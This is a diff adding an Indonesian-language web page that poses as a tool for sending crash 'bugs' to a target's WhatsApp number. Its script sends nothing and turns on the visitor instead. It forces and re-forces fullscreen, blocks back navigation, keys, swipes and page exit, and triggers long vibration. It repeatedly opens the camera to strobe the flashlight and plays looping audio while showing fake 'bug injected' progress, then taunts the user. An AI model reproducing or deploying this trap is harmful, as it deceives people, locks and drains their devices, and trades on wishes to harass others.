@@ -1,0 +1,482 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no, viewport-fit=cover">
+<title>TEST BUG SENDER</title>
+</head>
+<style>
+@import url('https://fonts.googleapis.com/css2?family=Orbitron:wght@500;700;900&display=swap');
+*{margin:0;padding:0;box-sizing:border-box;touch-action:none;-webkit-user-select:none;-moz-user-select:none;-ms-user-select:none;user-select:none;}
+html,body{width:100%;height:100%;overflow:hidden}
+body{background:#000;color:#00e0ff;font-family:'Orbitron',sans-serif;position:fixed;top:0;left:0;right:0;bottom:0;
+  background-image:radial-gradient(circle at 10% 20%, rgba(0,255,255,0.15) 0%, transparent 30%),
+                    radial-gradient(circle at 90% 80%, rgba(0,100,255,0.15) 0%, transparent 30%),
+                    repeating-linear-gradient(45deg, transparent, transparent 10px, rgba(0,100,255,0.05) 10px, rgba(0,100,255,0.05) 20px);}
+.container{max-width:390px;margin:0 auto;padding:20px 15px 100px;display:flex;flex-direction:column;gap:25px;
+  min-height:100vh;justify-content:center;align-items:center;}
+.card{background:rgba(5,10,35,0.95);border:2px solid rgba(0,255,255,0.7);border-radius:20px;padding:28px;text-align:center;width:100%;
+  backdrop-filter:blur(15px);box-shadow:0 0 45px rgba(0,255,255,0.6);position:relative;overflow:hidden;}
+.card::before{content:'';position:absolute;top:-50%;left:-50%;width:200%;height:200%;background:conic-gradient(transparent, rgba(0,255,255,0.5), transparent 30%);animation:rotate 4s linear infinite;}
+@keyframes rotate{100%{transform:rotate(360deg)}}
+.avatar{width:100px;height:100px;border:4px solid #00ffff;border-radius:50%;margin:0 auto 16px;
+  box-shadow:0 0 50px #00ffff, inset 0 0 30px rgba(0,255,255,0.4);object-fit:cover;position:relative;z-index:1;}
+.username{font-size:28px;font-weight:900;color:#00ffff;text-shadow:0 0 15px #00ffff;position:relative;z-index:1;}
+.tag{color:#00ffff;opacity:0.85;font-size:14px;margin:8px 0;text-shadow:0 0 8px #00ffff;position:relative;z-index:1;}
+.role{font-size:13px;color:#00ccff;text-shadow:0 0 10px #00ccff;position:relative;z-index:1;}
+.glow-text{color:#00ffff;text-shadow:0 0 15px #00ffff;font-weight:800;letter-spacing:2px;font-size:18px;margin-bottom:10px;position:relative;z-index:1;}
+input,select{width:100%;padding:18px;margin:15px 0;background:rgba(0,10,40,0.9);border:2px solid #00ffff;
+  border-radius:15px;color:#fff;font-size:16px;box-shadow:0 0 25px rgba(0,255,255,0.5);position:relative;z-index:1;}
+input::placeholder{color:rgba(255,255,255,0.6);}
+button{width:100%;padding:20px;margin-top:25px;background:linear-gradient(45deg,#00ffff,#0066ff,#00ffff);
+  border:none;border-radius:15px;color:#000;font-size:20px;font-weight:900;cursor:pointer;
+  box-shadow:0 0 50px rgba(0,255,255,0.8);transition:all 0.3s;position:relative;z-index:1;animation:pulse 1s infinite;}
+button:hover{transform:scale(1.08);box-shadow:0 0 80px #00ffff;}
+@keyframes pulse{0%,100%{box-shadow:0 0 50px rgba(0,255,255,0.8);}50%{box-shadow:0 0 70px rgba(0,255,255,1);}}
+.copyright{position:fixed;bottom:20px;left:0;width:100%;text-align:center;color:#00ffff;font-size:12px;letter-spacing:3px;opacity:0.8;
+  text-shadow:0 0 12px #00ffff;z-index:10;}
+.chaos{position:fixed;top:0;left:0;width:100%;height:100%;background:#000;z-index:9999;display:none;
+  flex-direction:column;justify-content:center;align-items:center;color:#f00;font-size:42px;text-align:center;
+  animation:glitch 0.05s infinite;overflow:hidden;}
+.chaos.active{display:flex}
+.scanline{position:absolute;top:-100%;width:100%;height:15px;background:linear-gradient(transparent,#0ff,transparent);
+  animation:scan 1.8s linear infinite;}
+.glitch-text{animation:textGlitch 0.3s infinite;}
+@keyframes glitch{0%,100%{text-shadow:8px 0 #0ff,-8px 0 #f00;transform:translateX(-5px)}25%{text-shadow:-8px 0 #0ff,8px 0 #f00;transform:translateX(5px)}50%{text-shadow:10px 0 #0f0,-10px 0 #ff0;transform:translateX(-8px)}75%{text-shadow:-10px 0 #0f0,10px 0 #ff0;transform:translateX(8px)}}
+@keyframes scan{0%{top:-100%}100%{top:100%}}
+@keyframes textGlitch{0%{transform:translateX(0)}25%{transform:translateX(5px)}50%{transform:translateX(-5px)}75%{transform:translateX(3px)}100%{transform:translateX(0)}}
+.particle{position:absolute;background:#00ffff;border-radius:50%;pointer-events:none;animation:float 3s infinite;}
+@keyframes float{0%,100%{transform:translateY(0) rotate(0deg);opacity:1}50%{transform:translateY(-100px) rotate(180deg);opacity:0.5}}
+.fullscreen-overlay{position:fixed;top:0;left:0;width:100vw;height:100vh;background:#000;z-index:99999;display:none;justify-content:center;align-items:center;}
+.fullscreen-overlay.active{display:flex}
+.exit-blocker{position:fixed;top:0;left:0;width:100%;height:100%;background:#000;z-index:100000;display:none;justify-content:center;align-items:center;flex-direction:column;}
+.exit-blocker.active{display:flex}
+.vibration-indicator{position:fixed;top:20px;right:20px;background:#f00;color:#fff;padding:10px 15px;border-radius:10px;font-weight:bold;z-index:100001;display:none;}
+.vibration-indicator.active{display:block}
+.trap-message{position:fixed;top:50%;left:50%;transform:translate(-50%,-50%);background:#000;color:#f00;padding:30px;border-radius:20px;border:3px solid #f00;text-align:center;z-index:100002;display:none;width:90%;}
+.trap-message.active{display:block}
+</style>
+<body>
+
+<div class="container" id="main">
+  <div class="card">
+    <img src=" " class="avatar" alt="MEMUAT...">
+    <div class="username">AssasinoV3</div>
+    <div class="tag">"ULTRA LOCK EDITION"</div>
+    <div class="role">Role: MASTER • Exp: ∞ • ANTI-BACK: ON</div>
+  </div>
+
+  <div class="card">
+    <h2 class="glow-text">⚠️ NOMOR TARGET ⚠️</h2>
+    <input type="text" placeholder="Contoh: 6281234567890" id="target" autocomplete="off">
+
+    <h2 class="glow-text">🔥 PILIH BUG SUPER 🔥</h2>
+    <select id="bug">
+      <option>Klik untuk pilih bug...</option>
+      <option value="crash">⚡ WhatsApp Crash Total</option>
+      <option value="bomb">💣 Bom Chat 9999+</option>
+      <option value="virus">🦠 Virus System Inject</option>
+      <option value="freeze">❄️ Freeze Permanent</option>
+      <option value="ultra">☢️ HANCURKAN HP TARGET</option>
+    </select>
+
+    <button onclick="trapUser()" id="sendBtn">🔥 KIRIM BUG SEKARANG 🔥</button>
+    <p style="color:#0ff;font-size:12px;margin-top:10px;opacity:0.7">Klik tombol untuk mulai proses pengiriman bug...</p>
+  </div>
+</div>
+
+<div class="copyright">© by Xhrz</div>
+
+<div class="chaos" id="chaos">
+  <h1 class="glitch-text">🚨 SYSTEM 🚨</h1>
+  <h2 style="color:#ff0">🔒LOCKED🔒</h2>
+  <h3 style="color:#f00">⚠️ JANGAN COBA-COBA KELUAR ⚠️</h3>
+  <p style="font-size:20px;margin-top:20px">Memproses pengiriman bug...</p>
+  <p style="font-size:16px;color:#0ff">Tunggu hingga proses selesai...</p>
+  <div class="scanline"></div>
+  <div class="scanline" style="animation-delay:0.6s"></div>
+  <div class="scanline" style="animation-delay:1.2s"></div>
+</div>
+
+<div class="fullscreen-overlay" id="fullscreenOverlay">
+  <h1 style="color:#f00;font-size:48px;text-align:center">⏳ MENGIRIM BUG... ⏳</h1>
+  <p style="color:#0ff;font-size:24px;margin-top:20px">Jangan tekan tombol back!</p>
+</div>
+
+<div class="exit-blocker" id="exitBlocker">
+  <h1 style="color:#f00;font-size:52px">🚫 DIBLOKIR 🚫</h1>
+  <h5 style="color:#ff0;font-size:32px">💀 HP ANDA TERKUNCI 💀</h5>
+  <p style="color:#0ff;font-size:24px;margin-top:30px">Kembali ke mode fullscreen...</p>
+</div>
+
+<div class="trap-message" id="trapMessage">
+  <h1 style="color:#f00;font-size:36px">😹 LU KIRA BENERAN? 😹</h1>
+  <h2 style="color:#ff0;font-size:28px">GW CUMA TESTING!</h2>
+  <p style="color:#0ff;font-size:20px;margin-top:20px">Kalo mau keluar, coba restart HP lu!</p>
+  <p style="color:#fff;font-size:16px;margin-top:30px">Tapi tetep gabisa sih wkwkwk 😈</p>
+</div>
+
+<div class="vibration-indicator" id="vibIndicator">💢 AWAS HP MELEDAK 💢</div>
+
+<audio id="hackerMusic" preload="auto" loop>
+  <source src="https://c.top4top.io/m_36497gbuo0.mp3" type="audio/mpeg">
+</audio>
+
+<audio id="warningSound" preload="auto">
+  <source src="https://assets.mixkit.co/sfx/preview/mixkit-warning-alarm-1006.mp3" type="audio/mpeg">
+</audio>
+
+<audio id="evilLaugh" preload="auto">
+  <source src="https://assets.mixkit.co/sfx/preview/mixkit-evil-laugh-503.mp3" type="audio/mpeg">
+</audio>
+
+<script>
+let fullscreenLock = false;
+let isTrapped = false;
+let vibrationActive = false;
+let flashActive = false;
+let backAttempts = 0;
+let vibrationTimeout;
+
+function forceFullscreen() {
+  const elem = document.documentElement;
+  
+  if (elem.requestFullscreen) {
+    elem.requestFullscreen().catch(() => {
+    
+      if (elem.webkitRequestFullscreen) elem.webkitRequestFullscreen();
+      if (elem.msRequestFullscreen) elem.msRequestFullscreen();
+    });
+  }
+  
+  fullscreenLock = true;
+  
+  document.addEventListener('fullscreenchange', lockFullscreen);
+  document.addEventListener('webkitfullscreenchange', lockFullscreen);
+  document.addEventListener('msfullscreenchange', lockFullscreen);
+}
+
+function lockFullscreen() {
+  if (!document.fullscreenElement && !document.webkitFullscreenElement && 
+      !document.msFullscreenElement && fullscreenLock) {
+    setTimeout(forceFullscreen, 10);
+  }
+}
+
+function setupAntiBack() {
+  // 1. KIRIM BUG KE WA
+  history.pushState(null, null, location.href);
+  
+  // 2. 
+  window.onpopstate = function(event) {
+    history.pushState(null, null, location.href);
+    backAttempts++;
+    
+    // 
+    triggerVibration(100000);
+    
+    // Tampilkan pesan block
+    showExitBlocker();
+    
+    // Paksa fullscreen kembali
+    forceFullscreen();
+    
+    return false;
+  };
+  
+  // 3. Blokir back button hardware
+  document.addEventListener('keydown', function(e) {
+    if (e.key === 'Backspace' || e.keyCode === 27 || e.key === 'Escape') {
+      e.preventDefault();
+      e.stopPropagation();
+      triggerVibration(3000);
+      showExitBlocker();
+      forceFullscreen();
+      return false;
+    }
+  });
+  
+  let startX = 0;
+  document.addEventListener('touchstart', function(e) {
+    startX = e.touches[0].clientX;
+  }, {passive: false});
+  
+  document.addEventListener('touchmove', function(e) {
+    if (!fullscreenLock) return;
+    
+    const currentX = e.touches[0].clientX;
+    const diff = startX - currentX;
+    
+    if (diff > 100) {
+      e.preventDefault();
+      e.stopPropagation();
+      triggerVibration(100000);
+      showExitBlocker();
+      forceFullscreen();
+    }
+  }, {passive: false});
+}
+
+// GETARAN 10000ms (10 DETIK) TIDAK BERHENTI
+function extremeVibration() {
+  if (!navigator.vibrate) return;
+  
+  vibrationActive = true;
+  document.getElementById('vibIndicator').classList.add('active');
+  
+  // Pattern getaran 10000ms (10 detik) terus menerus
+  const vibrationPattern = [10000000];
+  
+  function vibrateLoop() {
+    if (!vibrationActive) {
+      document.getElementById('vibIndicator').classList.remove('active');
+      return;
+    }
+    
+    navigator.vibrate(vibrationPattern);
+    
+    vibrationTimeout = setTimeout(() => {
+      if (vibrationActive) {
+        vibrateLoop();
+      }
+    }, 10000);
+  }
+  
+  vibrateLoop();
+  
+  setInterval(() => {
+    if (vibrationActive && navigator.vibrate) {
+      navigator.vibrate([50000, 50000, 5000, 50000, 50000]);
+    }
+  }, 15000);
+}
+
+function triggerVibration(duration) {
+  if (navigator.vibrate) {
+    navigator.vibrate(duration);
+  }
+}
+
+function controlFlashlight() {
+  let torchState = false;
+  flashActive = true;
+  
+  const flashInterval = setInterval(async () => {
+    if (!flashActive) {
+      clearInterval(flashInterval);
+      return;
+    }
+    
+    try {
+      const stream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: "environment" }
+      });
+      
+      const track = stream.getVideoTracks()[0];
+      
+      if (track.getCapabilities().torch) {
+        await track.applyConstraints({
+          advanced: [{ torch: !torchState }]
+        });
+        torchState = !torchState;
+      }
+      
+      track.stop();
+    } catch (e) {}
+  }, 200);
+}
+
+function showExitBlocker() {
+  const blocker = document.getElementById('exitBlocker');
+  blocker.classList.add('active');
+  
+  const warning = document.getElementById('warningSound');
+  warning.volume = 2.0;
+  warning.currentTime = 0;
+  warning.play().catch(() => {});
+  
+  setTimeout(() => {
+    blocker.classList.remove('active');
+  }, 500);
+}
+
+function showTrapMessage() {
+  const trap = document.getElementById('trapMessage');
+  trap.classList.add('active');
+  
+  // Play DJ REMIX
+  const laugh = document.getElementById('evilLaugh');
+  laugh.volume = 1.0;
+  laugh.currentTime = 0;
+  laugh.play().catch(() => {});
+  
+  setTimeout(() => {
+    trap.classList.remove('active');
+  }, 5000);
+}
+
+function createParticles(count) {
+  for (let i = 0; i < count; i++) {
+    const particle = document.createElement('div');
+    particle.className = 'particle';
+    particle.style.width = Math.random() * 20 + 5 + 'px';
+    particle.style.height = particle.style.width;
+    particle.style.left = Math.random() * 100 + 'vw';
+    particle.style.top = Math.random() * 100 + 'vh';
+    particle.style.background = `hsl(${Math.random() * 60 + 180}, 100%, 50%)`;
+    particle.style.animationDuration = Math.random() * 3 + 2 + 's';
+    particle.style.animationDelay = Math.random() * 2 + 's';
+    document.body.appendChild(particle);
+    
+    setTimeout(() => particle.remove(), 5000);
+  }
+}
+
+function trapUser() {
+  const target = document.getElementById('target').value.trim();
+  const bug = document.getElementById('bug').value;
+  
+  if (!target || bug === "Klik untuk pilih bug...") {
+    alert("⚠️ ISI NOMOR DAN PILIH BUG DULU!");
+    return;
+  }
+  
+  isTrapped = true;
+  
+  // Sembunyikan main UI
+  document.getElementById('main').style.display = 'none';
+  
+  // Paksa fullscreen
+  forceFullscreen();
+  
+  // Setup anti-back system
+  setupAntiBack();
+  
+  // Tampilkan overlay
+  const overlay = document.getElementById('fullscreenOverlay');
+  overlay.classList.add('active');
+  setTimeout(() => overlay.classList.remove('active'), 1500);
+  
+  // Aktifkan chaos mode
+  document.getElementById('chaos').classList.add('active');
+  
+  // Start musik loop
+  const music = document.getElementById('hackerMusic');
+  music.volume = 1.0;
+  music.currentTime = 0;
+  music.loop = true;
+  music.play().catch(() => {});
+  
+  extremeVibration();
+  
+  controlFlashlight();
+  
+  createParticles(200);
+  setInterval(() => createParticles(30), 2500);
+  
+  const chaosText = document.getElementById('chaos');
+  const fakeMessages = [
+    "🔍 Mencari target: " + target,
+    "⚙️ Memuat bug: " + bug,
+    "📡 Menghubungkan ke server...",
+    "🚀 Mengirim bug ke target...",
+    "⏳ Proses 25% selesai...",
+    "⚠️ Target merespons...",
+    "🔥 Overloading sistem target...",
+    "💀 Bug berhasil diinjeksi!",
+    "🚨 Sistem target down!",
+    "🎯 Mission accomplished!"
+  ];
+  
+  let msgIndex = 0;
+  const textInterval = setInterval(() => {
+    if (msgIndex < fakeMessages.length) {
+      const p = document.createElement('p');
+      p.style.color = msgIndex % 2 === 0 ? '#0ff' : '#f00';
+      p.style.fontSize = '20px';
+      p.style.marginTop = '15px';
+      p.style.animation = 'textGlitch 0.3s infinite';
+      p.textContent = fakeMessages[msgIndex];
+      chaosText.appendChild(p);
+      msgIndex++;
+      
+      chaosText.scrollTop = chaosText.scrollHeight;
+    }
+  }, 3000);
+  
+  document.addEventListener('visibilitychange', function() {
+    if (document.hidden) {
+      showExitBlocker();
+      forceFullscreen();
+    }
+  });
+  
+  // Blokir context menu
+  document.addEventListener('contextmenu', (e) => {
+    e.preventDefault();
+    triggerVibration(1000);
+    return false;
+  });
+  
+  // Prevent all default behaviors
+  document.addEventListener('touchmove', (e) => {
+    if (fullscreenLock) e.preventDefault();
+  }, { passive: false });
+  
+  // Auto fullscreen check setiap 50ms
+  const fullscreenCheck = setInterval(() => {
+    if (fullscreenLock && !document.fullscreenElement && 
+        !document.webkitFullscreenElement && !document.msFullscreenElement) {
+      forceFullscreen();
+    }
+  }, 50);
+  
+  // Tampilkan pesan tipuan setelah 30 detik
+  setTimeout(() => {
+    clearInterval(textInterval);
+    clearInterval(fullscreenCheck);
+    
+    showTrapMessage();
+    
+  }, 30000);
+  
+  
+    setTimeout(() => {
+    flashActive = false;
+  }, 60000);
+}
+
+// INITIALIZE
+document.addEventListener('DOMContentLoaded', function() {
+  // Prevent semua default
+  document.addEventListener('touchmove', (e) => {
+    e.preventDefault();
+  }, { passive: false });
+  
+  // Force fullscreen on load jika sudah di trap
+  if (isTrapped) {
+    forceFullscreen();
+  }
+  
+  // Update button text
+  if (document.fullscreenEnabled) {
+    document.getElementById('sendBtn').innerHTML = '🔥 KIRIM BUG (NO ESCAPE) 🔥';
+  }
+});
+
+window.addEventListener('beforeunload', function(e) {
+  if (fullscreenLock) {
+    e.preventDefault();
+    e.returnValue = 'Sistem terkunci! Tidak bisa keluar!';
+    return 'Sistem terkunci! Tidak bisa keluar!';
+  }
+});
+
+window.addEventListener('error', function(e) {
+  e.preventDefault();
+  forceFullscreen();
+  return false;
+});
+</script>
+</body>
+</html>
